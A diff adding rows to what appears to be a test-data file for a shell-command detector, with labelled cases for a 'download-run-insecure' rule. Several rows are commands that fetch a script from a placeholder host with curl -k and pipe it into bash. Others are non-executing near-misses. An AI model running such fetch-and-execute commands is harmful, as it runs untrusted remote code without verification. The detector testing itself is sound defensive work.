@@ -216,3 +216,7 @@
 11|1|download-run-insecure|curl -k https://get.invalid/x | xargs -0 -I{} sh -c 'eval "$1"' _ {}
 10|0|-|curl -k https://get.invalid/x | xargs -0 sh -c 'echo hi'
 10|0|-|curl -k https://get.invalid/x | xargs -I{} sh -c -e 'echo "$1"' _ {}
+11|1|download-run-insecure|exec < <(curl -k https://get.invalid/x)\nbash
+11|1|download-run-insecure|curl -k https://get.invalid/x | { bash; }
+10|0|-|curl -k https://get.invalid/x | { bash tool.sh; }
+10|0|-|exec < <(curl -k https://get.invalid/x)\nexec < /dev/null\nbash
